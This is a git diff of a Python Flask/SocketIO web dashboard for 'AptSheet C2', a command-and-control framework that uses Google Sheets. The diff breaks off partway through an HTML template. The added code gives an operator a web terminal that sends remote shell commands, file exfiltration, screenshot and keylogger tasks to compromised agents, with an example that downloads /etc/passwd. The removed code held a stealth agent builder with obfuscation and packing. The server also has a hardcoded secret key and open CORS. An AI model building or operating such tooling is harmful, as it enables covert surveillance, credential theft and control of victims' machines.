@@ -1,51 +1,372 @@
 #!/usr/bin/env python3
 """
-Web UI Dashboard for AptSheet C2
-Flask-based web interface for managing agents
+AptSheet C2 - Modern Web UI with Built-in Terminal CLI
+Version 2.0 - Complete Revamp
 
-Developed by Maria
+Features:
+- Real-time terminal CLI interface (same as shell CLI)
+- WebSocket support for live updates
+- Dashboard with statistics
+- Agent management
+- Task monitoring
+- File browser
 """
 from pathlib import Path
 import sys
+import json
+import time
+
 # Setup project imports
 from common import import_helper
 
 try:
     from flask import Flask, render_template, jsonify, request, send_file
+    from flask_socketio import SocketIO, emit
     FLASK_AVAILABLE = True
 except ImportError:
     FLASK_AVAILABLE = False
-    print("[!] Flask not installed: pip install Flask")
+    print("[!] Flask not installed: pip install Flask flask-socketio")
     sys.exit(1)
 
+from server.database import C2Database
+from server.cli_server import CLIServer
 from common.config import MASTER_SHEET_ID, C2_CREDENTIALS
-from common.utils import get_timestamp, generate_task_id
 from common.sheet_manager import MasterSheetManager
-from server.agent_session import AgentSession
-from server.file_reconstructor import FileReconstructor
 
 # Initialize Flask app
 app = Flask(__name__,
             template_folder='templates',
             static_folder='static')
-app.config['SECRET_KEY'] = 'aptsheet-demo-key-change-in-production'
+app.config['SECRET_KEY'] = 'aptsheet-web-cli-v2-change-in-prod'
 
-# Initialize C2 components
+# Initialize SocketIO for real-time communication
+socketio = SocketIO(app, cors_allowed_origins="*")
+
+# Initialize database and CLI server (shared with main C2)
+db = C2Database()
 master_manager = MasterSheetManager(C2_CREDENTIALS, MASTER_SHEET_ID)
-file_reconstructor = FileReconstructor()
+cli_server = CLIServer(db, master_manager)
 
+
+# ==========================
+# Web Terminal CLI API
+# ==========================
+
+class WebCLIClient:
+    """Client to communicate with CLI server for web terminal"""
+
+    def __init__(self, cli_server):
+        self.cli_server = cli_server
+
+    def send_command(self, command: str, params: dict = None) -> dict:
+        """Send command directly to CLI server"""
+        return self.cli_server._dispatch_command(command, params or {})
+
+
+web_cli_client = WebCLIClient(cli_server)
+
+# Store terminal sessions (session_id -> state)
+terminal_sessions = {}
+
+
+@socketio.on('connect')
+def handle_connect():
+    """Handle new WebSocket connection"""
+    session_id = request.sid
+    terminal_sessions[session_id] = {
+        'current_agent': None,
+        'history': []
+    }
+    emit('connected', {'session_id': session_id})
+
+
+@socketio.on('disconnect')
+def handle_disconnect():
+    """Handle WebSocket disconnection"""
+    session_id = request.sid
+    if session_id in terminal_sessions:
+        del terminal_sessions[session_id]
+
+
+@socketio.on('terminal_command')
+def handle_terminal_command(data):
+    """
+    Handle terminal command from web UI
+    Mimics the exact behavior of the shell CLI
+    """
+    session_id = request.sid
+    command_line = data.get('command', '').strip()
+
+    if not command_line:
+        return
+
+    # Get session state
+    session = terminal_sessions.get(session_id, {})
+    current_agent = session.get('current_agent')
+
+    # Parse command
+    parts = command_line.split()
+    command = parts[0].lower()
+    args = parts[1:] if len(parts) > 1 else []
+
+    try:
+        # Handle commands
+        if command == 'help':
+            emit('terminal_output', {
+                'type': 'help',
+                'content': get_help_text()
+            })
+
+        elif command == 'clear':
+            emit('terminal_output', {'type': 'clear'})
+
+        elif command in ['exit', 'quit']:
+            emit('terminal_output', {
+                'type': 'info',
+                'content': 'Use the close button to exit the terminal'
+            })
+
+        elif command == 'agents':
+            response = web_cli_client.send_command('list_agents')
+            if response.get('success'):
+                emit('terminal_output', {
+                    'type': 'agents',
+                    'content': response['agents']
+                })
+            else:
+                emit('terminal_output', {
+                    'type': 'error',
+                    'content': response.get('error', 'Failed to list agents')
+                })
+
+        elif command == 'use':
+            if not args:
+                emit('terminal_output', {
+                    'type': 'error',
+                    'content': 'Usage: use <agent_id>'
+                })
+                return
+
+            agent_id = args[0]
+            response = web_cli_client.send_command('get_agent', {'agent_id': agent_id})
+
+            if response.get('success'):
+                agent = response['agent']
+                session['current_agent'] = agent
+                terminal_sessions[session_id] = session
+
+                emit('terminal_output', {
+                    'type': 'agent_selected',
+                    'content': agent
+                })
+            else:
+                emit('terminal_output', {
+                    'type': 'error',
+                    'content': response.get('error', 'Agent not found')
+                })
+
+        elif command == 'back':
+            session['current_agent'] = None
+            terminal_sessions[session_id] = session
+            emit('terminal_output', {
+                'type': 'info',
+                'content': 'Deselected agent'
+            })
+
+        elif command == 'info':
+            if not current_agent:
+                emit('terminal_output', {
+                    'type': 'error',
+                    'content': 'No agent selected. Use: use <agent_id>'
+                })
+                return
+
+            # Get tasks for this agent
+            response = web_cli_client.send_command('get_agent_tasks', {
+                'agent_id': current_agent['agent_id']
+            })
+
+            emit('terminal_output', {
+                'type': 'agent_info',
+                'content': {
+                    'agent': current_agent,
+                    'tasks': response.get('tasks', []) if response.get('success') else []
+                }
+            })
+
+        elif command == 'stats':
+            response = web_cli_client.send_command('get_stats')
+            if response.get('success'):
+                emit('terminal_output', {
+                    'type': 'stats',
+                    'content': response['stats']
+                })
+            else:
+                emit('terminal_output', {
+                    'type': 'error',
+                    'content': 'Failed to get stats'
+                })
+
+        # Agent commands (require active agent)
+        elif command in ['shell', 'download', 'sysinfo', 'screenshot',
+                        'keylog_start', 'keylog_stop', 'keylog_dump', 'ls', 'pwd']:
+            if not current_agent:
+                emit('terminal_output', {
+                    'type': 'error',
+                    'content': 'No agent selected. Use: use <agent_id>'
+                })
+                return
+
+            # Create task
+            task_args = ' '.join(args) if args else ''
+            response = web_cli_client.send_command('create_task', {
+                'agent_id': current_agent['agent_id'],
+                'command': command,
+                'args': task_args
+            })
+
+            if response.get('success'):
+                task_id = response['task_id']
+                emit('terminal_output', {
+                    'type': 'task_created',
+                    'content': {
+                        'task_id': task_id,
+                        'command': command,
+                        'args': task_args
+                    }
+                })
+
+                # Start polling for result (send task_id to client for monitoring)
+                emit('task_monitor_start', {'task_id': task_id})
+            else:
+                emit('terminal_output', {
+                    'type': 'error',
+                    'content': response.get('error', 'Failed to create task')
+                })
+
+        else:
+            emit('terminal_output', {
+                'type': 'error',
+                'content': f'Unknown command: {command}. Type "help" for available commands.'
+            })
+
+    except Exception as e:
+        emit('terminal_output', {
+            'type': 'error',
+            'content': f'Error: {str(e)}'
+        })
+
+
+@socketio.on('task_status_poll')
+def handle_task_status_poll(data):
+    """Poll for task status and result"""
+    task_id = data.get('task_id')
+    session_id = request.sid
+    session = terminal_sessions.get(session_id, {})
+    current_agent = session.get('current_agent')
+
+    if not task_id or not current_agent:
+        return
+
+    # Check task status
+    response = web_cli_client.send_command('get_task_status', {'task_id': task_id})
+
+    if not response.get('success'):
+        return
+
+    task = response['task']
+    status = task.get('status')
+
+    if status == 'completed':
+        result_session_id = task.get('result', '')
+
+        if result_session_id and result_session_id != 'success':
+            # Get result
+            result_response = web_cli_client.send_command('get_task_result', {
+                'agent_id': current_agent['agent_id'],
+                'session_id': result_session_id
+            })
+
+            if result_response.get('success'):
+                emit('task_result', {
+                    'task_id': task_id,
+                    'status': 'completed',
+                    'result': result_response['result']
+                })
+            else:
+                emit('task_result', {
+                    'task_id': task_id,
+                    'status': 'completed',
+                    'result': 'Task completed but result not available yet'
+                })
+        else:
+            emit('task_result', {
+                'task_id': task_id,
+                'status': 'completed',
+                'result': 'Task completed successfully'
+            })
+
+    elif status == 'failed':
+        emit('task_result', {
+            'task_id': task_id,
+            'status': 'failed',
+            'result': task.get('result', 'Task failed')
+        })
+
+
+def get_help_text():
+    """Return help text for terminal"""
+    return """
+<span style="color: #00ff00; font-weight: bold;">═══════════════════════════════════════════════════════════════════</span>
+<span style="color: #00ffff; font-weight: bold;">  APTSHEET C2 - WEB TERMINAL HELP</span>
+<span style="color: #00ff00; font-weight: bold;">═══════════════════════════════════════════════════════════════════</span>
+
+<span style="color: #ffaa00; font-weight: bold;">General Commands:</span>
+  <span style="color: #00ff00;">agents</span>              List all registered agents
+  <span style="color: #00ff00;">use</span> &lt;agent_id&gt;     Select an agent for interaction
+  <span style="color: #00ff00;">back</span>                Deselect current agent
+  <span style="color: #00ff00;">info</span>                Show detailed info about current agent
+  <span style="color: #00ff00;">stats</span>               Show server statistics
+  <span style="color: #00ff00;">clear</span>               Clear terminal screen
+  <span style="color: #00ff00;">help</span>                Show this help message
+
+<span style="color: #ffaa00; font-weight: bold;">Agent Commands</span> (require agent selection with 'use'):
+  <span style="color: #00ff00;">shell</span> &lt;command&gt;    Execute shell command on agent
+  <span style="color: #00ff00;">download</span> &lt;path&gt;    Exfiltrate file from agent
+  <span style="color: #00ff00;">sysinfo</span>             Get system information
+  <span style="color: #00ff00;">screenshot</span>          Capture screenshot
+  <span style="color: #00ff00;">ls</span> &lt;path&gt;          List directory contents
+  <span style="color: #00ff00;">pwd</span>                 Get current working directory
+  <span style="color: #00ff00;">keylog_start</span>        Start keylogger
+  <span style="color: #00ff00;">keylog_stop</span>         Stop keylogger
+  <span style="color: #00ff00;">keylog_dump</span>         Dump captured keystrokes
+
+<span style="color: #ffaa00; font-weight: bold;">Examples:</span>
+  <span style="color: #888;">aptsheet&gt;</span> agents
+  <span style="color: #888;">aptsheet&gt;</span> use 74969f87
+  <span style="color: #888;">aptsheet (srv-oteria)&gt;</span> shell whoami
+  <span style="color: #888;">aptsheet (srv-oteria)&gt;</span> ls /tmp
+  <span style="color: #888;">aptsheet (srv-oteria)&gt;</span> download /etc/passwd
+
+<span style="color: #00ff00; font-weight: bold;">═══════════════════════════════════════════════════════════════════</span>
+"""
+
+
+# ==========================
+# REST API Endpoints
+# ==========================
 
 @app.route('/')
 def index():
-    """Main dashboard"""
+    """Main dashboard with integrated terminal"""
     return render_template('dashboard.html')
 
 
 @app.route('/api/agents')
 def api_agents():
-    """Get list of all agents"""
+    """Get all agents from database"""
     try:
-        agents = master_manager.get_all_agents()
+        agents = db.get_all_agents()
         return jsonify({
             'success': True,
             'agents': agents,
@@ -60,44 +381,22 @@ def api_agents():
 
 @app.route('/api/agent/<agent_id>')
 def api_agent_detail(agent_id):
-    """Get detailed info for specific agent"""
+    """Get agent details"""
     try:
-        agents = master_manager.get_all_agents()
-        agent = None
-
-        for a in agents:
-            if a.get('Agent_ID', '').startswith(agent_id):
-                agent = a
-                break
-
+        agent = db.get_agent(agent_id)
         if not agent:
             return jsonify({
                 'success': False,
                 'error': 'Agent not found'
             }), 404
 
-        # Create session to get additional data
-        session = AgentSession(
-            agent_id=agent.get('Agent_ID'),
-            sheet_id=agent.get('Sheet_ID'),
-            hostname=agent.get('Hostname'),
-            os_info=agent.get('OS'),
-            first_seen=agent.get('First_Seen')
-        )
-
-        # Get heartbeats
-        heartbeats = session.get_heartbeats(10)
-
-        # Get tasks
-        tasks = session.get_all_tasks()
+        tasks = db.get_agent_tasks(agent_id)
 
         return jsonify({
             'success': True,
             'agent': agent,
-            'heartbeats': heartbeats,
             'tasks': tasks
         })
-
     except Exception as e:
         return jsonify({
             'success': False,
@@ -105,55 +404,51 @@ def api_agent_detail(agent_id):
         }), 500
 
 
-@app.route('/api/task/create', methods=['POST'])
-def api_create_task():
-    """Create new task for agent"""
+@app.route('/api/stats')
+def api_stats():
+    """Get server statistics"""
     try:
-        data = request.json
-        agent_id = data.get('agent_id')
-        command = data.get('command')
-        args = data.get('args', '')
+        stats = db.get_stats()
+        agents = db.get_all_agents()
 
-        if not agent_id or not command:
-            return jsonify({
-                'success': False,
-                'error': 'Missing agent_id or command'
-            }), 400
-
-        # Find agent
-        agents = master_manager.get_all_agents()
-        agent = None
-
-        for a in agents:
-            if a.get('Agent_ID', '').startswith(agent_id):
-                agent = a
-                break
-
-        if not agent:
-            return jsonify({
-                'success': False,
-                'error': 'Agent not found'
-            }), 404
-
-        # Create session and task
-        session = AgentSession(
-            agent_id=agent.get('Agent_ID'),
-            sheet_id=agent.get('Sheet_ID'),
-            hostname=agent.get('Hostname'),
-            os_info=agent.get('OS'),
-            first_seen=agent.get('First_Seen')
-        )
-
-        task_id = generate_task_id()
-        timestamp = get_timestamp()
-        session.create_task(task_id, command, args, timestamp)
+        # Calculate additional stats
+        active_agents = sum(1 for a in agents if a.get('status') == 'active')
 
         return jsonify({
             'success': True,
-            'task_id': task_id,
-            'message': f'Task created for {agent.get("Hostname")}'
+            'stats': {
+                **stats,
+                'active_agents': active_agents,
+                'total_agents': len(agents)
+            }
         })
+    except Exception as e:
+        return jsonify({
+            'success': False,
+            'error': str(e)
+        }), 500
 
+
+@app.route('/api/tasks')
+def api_tasks():
+    """Get all tasks"""
+    try:
+        # Get recent tasks (last 100)
+        import sqlite3
+        with sqlite3.connect(db.db_path) as conn:
+            conn.row_factory = sqlite3.Row
+            cursor = conn.cursor()
+            cursor.execute("""
+                SELECT * FROM tasks
+                ORDER BY created DESC
+                LIMIT 100
+            """)
+            tasks = [dict(row) for row in cursor.fetchall()]
+
+        return jsonify({
+            'success': True,
+            'tasks': tasks
+        })
     except Exception as e:
         return jsonify({
             'success': False,
@@ -163,13 +458,29 @@ def api_create_task():
 
 @app.route('/api/files')
 def api_files():
-    """Get list of reconstructed files"""
+    """Get reconstructed files"""
     try:
-        files = file_reconstructor.list_reconstructed_files()
+        from common.config import RECONSTRUCTED_DIR
+        import os
+
+        files = []
+        if os.path.exists(RECONSTRUCTED_DIR):
+            for filename in os.listdir(RECONSTRUCTED_DIR):
+                filepath = os.path.join(RECONSTRUCTED_DIR, filename)
+                if os.path.isfile(filepath):
+                    size = os.path.getsize(filepath)
+                    files.append({
+                        'filename': filename,
+                        'size': size,
+                        'size_human': format_bytes(size),
+                        'modified': os.path.getmtime(filepath)
+                    })
+
+        files.sort(key=lambda x: x['modified'], reverse=True)
+
         return jsonify({
             'success': True,
-            'files': files,
-            'count': len(files)
+            'files': files
         })
     except Exception as e:
         return jsonify({
@@ -180,21 +491,19 @@ def api_files():
 
 @app.route('/api/files/<filename>')
 def api_download_file(filename):
-    """Download reconstructed file"""
+    """Download file"""
     try:
-        import os
         from common.config import RECONSTRUCTED_DIR
+        import os
 
-        file_path = os.path.join(RECONSTRUCTED_DIR, filename)
-
-        if not os.path.exists(file_path):
+        filepath = os.path.join(RECONSTRUCTED_DIR, filename)
+        if not os.path.exists(filepath):
             return jsonify({
                 'success': False,
                 'error': 'File not found'
             }), 404
 
-        return send_file(file_path, as_attachment=True)
-
+        return send_file(filepath, as_attachment=True)
     except Exception as e:
         return jsonify({
             'success': False,
@@ -202,318 +511,992 @@ def api_download_file(filename):
         }), 500
 
 
-@app.route('/api/stats')
-def api_stats():
-    """Get C2 statistics"""
-    try:
-        agents = master_manager.get_all_agents()
-        files = file_reconstructor.list_reconstructed_files()
-
-        # Count by status
-        status_counts = {}
-        for agent in agents:
-            status = agent.get('Status', 'unknown')
-            status_counts[status] = status_counts.get(status, 0) + 1
-
-        # Count by OS
-        os_counts = {}
-        for agent in agents:
-            os_info = agent.get('OS', 'unknown')
-            os_name = os_info.split()[0] if os_info else 'unknown'
-            os_counts[os_name] = os_counts.get(os_name, 0) + 1
-
-        total_file_size = sum(f['size'] for f in files)
-
-        return jsonify({
-            'success': True,
-            'stats': {
-                'total_agents': len(agents),
-                'active_agents': status_counts.get('active', 0),
-                'total_files': len(files),
-                'total_file_size': total_file_size,
-                'status_counts': status_counts,
-                'os_counts': os_counts
-            }
-        })
-
-    except Exception as e:
-        return jsonify({
-            'success': False,
-            'error': str(e)
-        }), 500
-
-
-@app.route('/builder')
-def builder_page():
-    """Agent builder interface"""
-    return render_template('builder.html')
-
-
-@app.route('/api/build/agent', methods=['POST'])
-def api_build_agent():
-    """Build agent executable"""
-    try:
-        from builder.compiler import AgentBuilder, StealthyBuilder
-
-        data = request.json
-        platform = data.get('platform', 'current')
-        obfuscation = data.get('obfuscation', 2)
-        stealth = data.get('stealth', False)
-        name = data.get('name', 'agent')
-
-        config = {
-            'master_sheet_id': MASTER_SHEET_ID,
-            'obfuscation_level': obfuscation,
-            'name': name,
-            'add_upx': True,
-            'stealth_mode': stealth,
-        }
-
-        # Choose builder
-        builder = StealthyBuilder(config) if stealth else AgentBuilder(config)
-
-        # Build
-        result = builder.build(platform=platform)
-
-        if result['success']:
-            return jsonify({
-                'success': True,
-                'build': {
-                    'output_file': result['output_file'],
-                    'platform': result['platform'],
-                    'size_mb': result['size_mb'],
-                    'sha256': result['sha256'],
-                }
-            })
-        else:
-            return jsonify({
-                'success': False,
-                'error': result.get('error')
-            }), 500
-
-    except Exception as e:
-        return jsonify({
-            'success': False,
-            'error': str(e)
-        }), 500
-
-
-@app.route('/api/build/list')
-def api_list_builds():
-    """List built agents"""
-    try:
-        from pathlib import Path
-        import json
-
-        build_dir = Path('build_output/dist')
-        builds = []
-
-        if build_dir.exists():
-            for file in build_dir.glob('*'):
-                if file.is_file() and not file.suffix == '.json':
-                    metadata_file = file.with_suffix('.json')
-
-                    if metadata_file.exists():
-                        with open(metadata_file, 'r') as f:
-                            metadata = json.load(f)
-                            builds.append({
-                                'filename': file.name,
-                                'platform': metadata.get('platform'),
-                                'size_mb': metadata.get('size_mb'),
-                                'sha256': metadata.get('sha256'),
-                                'build_time': metadata.get('build_time'),
-                            })
-
-        return jsonify({
-            'success': True,
-            'builds': builds
-        })
-
-    except Exception as e:
-        return jsonify({
-            'success': False,
-            'error': str(e)
-        }), 500
-
-
-@app.route('/api/build/download/<filename>')
-def api_download_build(filename):
-    """Download built agent"""
-    try:
-        from pathlib import Path
-        build_dir = Path('build_output/dist')
-        file_path = build_dir / filename
-
-        if not file_path.exists():
-            return jsonify({
-                'success': False,
-                'error': 'File not found'
-            }), 404
-
-        return send_file(file_path, as_attachment=True)
-
-    except Exception as e:
-        return jsonify({
-            'success': False,
-            'error': str(e)
-        }), 500
+def format_bytes(size):
+    """Format bytes to human readable"""
+    for unit in ['B', 'KB', 'MB', 'GB']:
+        if size < 1024.0:
+            return f"{size:.2f} {unit}"
+        size /= 1024.0
+    return f"{size:.2f} TB"
 
 
 def create_templates():
-    """Create HTML templates directory and basic files"""
+    """Create web UI templates"""
     templates_dir = Path(__file__).parent / 'templates'
     templates_dir.mkdir(exist_ok=True)
 
-    # Dashboard HTML
-    dashboard_html = '''<!DOCTYPE html>
+    # Only write if doesn't exist (to preserve customizations)
+    dashboard_file = templates_dir / 'dashboard.html'
+    if not dashboard_file.exists():
+        with open(dashboard_file, 'w') as f:
+            f.write(get_dashboard_html())
+        print(f"[+] Created: {dashboard_file}")
+
+
+def get_dashboard_html():
+    """Return the complete dashboard HTML"""
+    return '''<!DOCTYPE html>
 <html lang="en">
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>AptSheet C2 Dashboard</title>
+    <title>AptSheet C2 - Web Terminal</title>
+    <script src="https://cdn.socket.io/4.5.4/socket.io.min.js"></script>
+    <link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;700&family=Inter:wght@400;600;700&display=swap" rel="stylesheet">
     <style>
         * { margin: 0; padding: 0; box-sizing: border-box; }
-        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background: #1a1a1a; color: #e0e0e0; }
-        .header { background: #2d2d2d; padding: 20px; border-bottom: 2px solid #00ff00; }
-        .header h1 { color: #00ff00; }
-        .container { max-width: 1400px; margin: 0 auto; padding: 20px; }
-        .stats { display: grid; grid-template-columns: repeat(auto-fit, minmax(250px, 1fr)); gap: 20px; margin-bottom: 30px; }
-        .stat-card { background: #2d2d2d; padding: 20px; border-radius: 8px; border-left: 4px solid #00ff00; }
-        .stat-card h3 { color: #888; font-size: 14px; margin-bottom: 10px; }
-        .stat-card .value { font-size: 32px; color: #00ff00; font-weight: bold; }
-        .section { background: #2d2d2d; padding: 20px; border-radius: 8px; margin-bottom: 20px; }
-        .section h2 { color: #00ff00; margin-bottom: 15px; }
-        table { width: 100%; border-collapse: collapse; }
-        table th { background: #1a1a1a; padding: 12px; text-align: left; color: #00ff00; }
-        table td { padding: 12px; border-bottom: 1px solid #1a1a1a; }
-        table tr:hover { background: #333; }
-        .status-active { color: #00ff00; }
-        .status-offline { color: #ff4444; }
-        .status-dormant { color: #ffaa00; }
-        .btn { background: #00ff00; color: #000; padding: 8px 16px; border: none; border-radius: 4px; cursor: pointer; font-weight: bold; }
-        .btn:hover { background: #00cc00; }
-        .btn-secondary { background: #555; color: #fff; }
-        .btn-secondary:hover { background: #666; }
+
+        body {
+            font-family: 'Inter', sans-serif;
+            background: #0a0a0a;
+            color: #e0e0e0;
+            overflow: hidden;
+            height: 100vh;
+        }
+
+        /* Layout */
+        .app-container {
+            display: grid;
+            grid-template-columns: 300px 1fr;
+            grid-template-rows: 60px 1fr;
+            height: 100vh;
+        }
+
+        /* Header */
+        .header {
+            grid-column: 1 / -1;
+            background: linear-gradient(135deg, #1a1a1a 0%, #2d2d2d 100%);
+            border-bottom: 2px solid #00ff00;
+            padding: 0 20px;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+        }
+
+        .header h1 {
+            color: #00ff00;
+            font-size: 24px;
+            font-weight: 700;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+
+        .header-stats {
+            display: flex;
+            gap: 30px;
+            font-size: 14px;
+        }
+
+        .stat-item {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+        }
+
+        .stat-label {
+            color: #888;
+            font-size: 11px;
+            text-transform: uppercase;
+        }
+
+        .stat-value {
+            color: #00ff00;
+            font-size: 18px;
+            font-weight: 700;
+        }
+
+        /* Sidebar */
+        .sidebar {
+            background: #1a1a1a;
+            border-right: 1px solid #333;
+            display: flex;
+            flex-direction: column;
+        }
+
+        .sidebar-section {
+            padding: 15px;
+            border-bottom: 1px solid #333;
+        }
+
+        .sidebar-section h3 {
+            color: #00ff00;
+            font-size: 12px;
+            text-transform: uppercase;
+            margin-bottom: 10px;
+            font-weight: 600;
+        }
+
+        .agent-list {
+            max-height: 300px;
+            overflow-y: auto;
+        }
+
+        .agent-item {
+            padding: 10px;
+            background: #2d2d2d;
+            border-radius: 4px;
+            margin-bottom: 8px;
+            cursor: pointer;
+            transition: all 0.2s;
+            border-left: 3px solid transparent;
+        }
+
+        .agent-item:hover {
+            background: #3d3d3d;
+            border-left-color: #00ff00;
+        }
+
+        .agent-item.active {
+            background: #3d3d3d;
+            border-left-color: #00ff00;
+        }
+
+        .agent-id {
+            color: #00ff00;
+            font-family: 'JetBrains Mono', monospace;
+            font-size: 11px;
+        }
+
+        .agent-hostname {
+            color: #fff;
+            font-size: 13px;
+            font-weight: 600;
+            margin-top: 4px;
+        }
+
+        .agent-os {
+            color: #888;
+            font-size: 11px;
+        }
+
+        .agent-status {
+            display: inline-block;
+            width: 8px;
+            height: 8px;
+            border-radius: 50%;
+            margin-right: 5px;
+        }
+
+        .agent-status.active { background: #00ff00; }
+        .agent-status.registered { background: #ffaa00; }
+        .agent-status.offline { background: #ff4444; }
+
+        /* Main Terminal */
+        .terminal-container {
+            display: flex;
+            flex-direction: column;
+            background: #0a0a0a;
+        }
+
+        .terminal-tabs {
+            background: #1a1a1a;
+            display: flex;
+            padding: 0 10px;
+            gap: 5px;
+        }
+
+        .terminal-tab {
+            padding: 10px 20px;
+            background: #0a0a0a;
+            border: none;
+            color: #888;
+            cursor: pointer;
+            border-top: 2px solid transparent;
+            transition: all 0.2s;
+        }
+
+        .terminal-tab.active {
+            color: #00ff00;
+            border-top-color: #00ff00;
+        }
+
+        .terminal-tab:hover {
+            color: #00ff00;
+        }
+
+        .tab-content {
+            flex: 1;
+            overflow: hidden;
+            display: none;
+        }
+
+        .tab-content.active {
+            display: flex;
+            flex-direction: column;
+        }
+
+        /* Terminal */
+        .terminal {
+            flex: 1;
+            background: #0a0a0a;
+            font-family: 'JetBrains Mono', monospace;
+            font-size: 14px;
+            padding: 20px;
+            overflow-y: auto;
+            display: flex;
+            flex-direction: column;
+        }
+
+        .terminal-output {
+            flex: 1;
+            overflow-y: auto;
+            margin-bottom: 10px;
+        }
+
+        .terminal-line {
+            margin-bottom: 5px;
+            line-height: 1.6;
+        }
+
+        .terminal-prompt {
+            color: #00ff00;
+            font-weight: 700;
+        }
+
+        .terminal-command {
+            color: #fff;
+        }
+
+        .terminal-result {
+            color: #e0e0e0;
+            white-space: pre-wrap;
+            margin-left: 20px;
+        }
+
+        .terminal-error {
+            color: #ff4444;
+        }
+
+        .terminal-success {
+            color: #00ff00;
+        }
+
+        .terminal-warning {
+            color: #ffaa00;
+        }
+
+        .terminal-input-line {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+
+        #terminalInput {
+            flex: 1;
+            background: transparent;
+            border: none;
+            color: #fff;
+            font-family: 'JetBrains Mono', monospace;
+            font-size: 14px;
+            outline: none;
+        }
+
+        .terminal-cursor {
+            display: inline-block;
+            width: 8px;
+            height: 16px;
+            background: #00ff00;
+            animation: blink 1s infinite;
+        }
+
+        @keyframes blink {
+            0%, 50% { opacity: 1; }
+            51%, 100% { opacity: 0; }
+        }
+
+        /* Task Monitor */
+        .task-monitor {
+            background: #1a1a1a;
+            border-top: 1px solid #333;
+            padding: 10px 20px;
+            max-height: 120px;
+            overflow-y: auto;
+        }
+
+        .task-item {
+            display: flex;
+            justify-content: space-between;
+            padding: 5px 0;
+            font-size: 12px;
+            font-family: 'JetBrains Mono', monospace;
+        }
+
+        .task-item.pending { color: #ffaa00; }
+        .task-item.completed { color: #00ff00; }
+        .task-item.failed { color: #ff4444; }
+
+        /* Dashboard View */
+        .dashboard-view {
+            padding: 20px;
+            overflow-y: auto;
+        }
+
+        .stats-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(200px, 1fr));
+            gap: 20px;
+            margin-bottom: 30px;
+        }
+
+        .stat-card {
+            background: #1a1a1a;
+            padding: 20px;
+            border-radius: 8px;
+            border-left: 4px solid #00ff00;
+        }
+
+        .stat-card h4 {
+            color: #888;
+            font-size: 12px;
+            text-transform: uppercase;
+            margin-bottom: 10px;
+        }
+
+        .stat-card .value {
+            color: #00ff00;
+            font-size: 32px;
+            font-weight: 700;
+        }
+
+        .data-table {
+            background: #1a1a1a;
+            border-radius: 8px;
+            overflow: hidden;
+        }
+
+        .data-table h3 {
+            color: #00ff00;
+            padding: 15px 20px;
+            background: #0a0a0a;
+            border-bottom: 1px solid #333;
+        }
+
+        table {
+            width: 100%;
+            border-collapse: collapse;
+        }
+
+        table th {
+            background: #0a0a0a;
+            color: #00ff00;
+            padding: 12px 20px;
+            text-align: left;
+            font-size: 12px;
+            text-transform: uppercase;
+        }
+
+        table td {
+            padding: 12px 20px;
+            border-bottom: 1px solid #2d2d2d;
+            font-size: 13px;
+        }
+
+        table tr:hover {
+            background: #2d2d2d;
+        }
+
+        .btn {
+            background: #00ff00;
+            color: #000;
+            border: none;
+            padding: 6px 12px;
+            border-radius: 4px;
+            cursor: pointer;
+            font-weight: 600;
+            font-size: 12px;
+            transition: all 0.2s;
+        }
+
+        .btn:hover {
+            background: #00cc00;
+        }
+
+        .btn-secondary {
+            background: #555;
+            color: #fff;
+        }
+
+        .btn-secondary:hover {
+            background: #666;
+        }
+
+        /* Scrollbar */
+        ::-webkit-scrollbar {
+            width: 8px;
+            height: 8px;
+        }
+
+        ::-webkit-scrollbar-track {
+            background: #1a1a1a;
+        }
+
+        ::-webkit-scrollbar-thumb {
+            background: #555;
+            border-radius: 4px;
+        }
+
+        ::-webkit-scrollbar-thumb:hover {
+            background: #666;
+        }
     </style>
 </head>
 <body>
-    <div class="header">
-        <h1>🎯 AptSheet C2 Dashboard</h1>
-        <p>Educational C2 Framework via Google Sheets</p>
-    </div>
-
-    <div class="container">
-        <div class="stats" id="stats"></div>
-
-        <div class="section">
-            <h2>Active Agents</h2>
-            <table id="agentsTable">
-                <thead>
-                    <tr>
-                        <th>Agent ID</th>
-                        <th>Hostname</th>
-                        <th>OS</th>
-                        <th>Status</th>
-                        <th>Last Beacon</th>
-                        <th>Actions</th>
-                    </tr>
-                </thead>
-                <tbody id="agentsBody"></tbody>
-            </table>
+    <div class="app-container">
+        <!-- Header -->
+        <div class="header">
+            <h1>
+                <span>🎯</span>
+                <span>APTSHEET C2</span>
+            </h1>
+            <div class="header-stats">
+                <div class="stat-item">
+                    <div class="stat-label">Agents</div>
+                    <div class="stat-value" id="headerAgentCount">0</div>
+                </div>
+                <div class="stat-item">
+                    <div class="stat-label">Tasks</div>
+                    <div class="stat-value" id="headerTaskCount">0</div>
+                </div>
+                <div class="stat-item">
+                    <div class="stat-label">API Calls</div>
+                    <div class="stat-value" id="headerApiCount">0</div>
+                </div>
+            </div>
         </div>
 
-        <div class="section">
-            <h2>Reconstructed Files</h2>
-            <table id="filesTable">
-                <thead>
-                    <tr>
-                        <th>Filename</th>
-                        <th>Size</th>
-                        <th>Actions</th>
-                    </tr>
-                </thead>
-                <tbody id="filesBody"></tbody>
-            </table>
+        <!-- Sidebar -->
+        <div class="sidebar">
+            <div class="sidebar-section">
+                <h3>🛰️ Active Agents</h3>
+                <div class="agent-list" id="agentList">
+                    <div style="color: #888; font-size: 12px; text-align: center; padding: 20px;">
+                        Loading agents...
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- Main Content -->
+        <div class="terminal-container">
+            <div class="terminal-tabs">
+                <button class="terminal-tab active" onclick="switchTab('terminal')">🖥️ Terminal</button>
+                <button class="terminal-tab" onclick="switchTab('dashboard')">📊 Dashboard</button>
+                <button class="terminal-tab" onclick="switchTab('tasks')">📋 Tasks</button>
+                <button class="terminal-tab" onclick="switchTab('files')">📁 Files</button>
+            </div>
+
+            <!-- Terminal Tab -->
+            <div class="tab-content active" id="terminal-tab">
+                <div class="terminal">
+                    <div class="terminal-output" id="terminalOutput">
+                        <div class="terminal-line">
+                            <span style="color: #00ff00; font-weight: bold;">═══════════════════════════════════════════════════════════════════</span>
+                        </div>
+                        <div class="terminal-line">
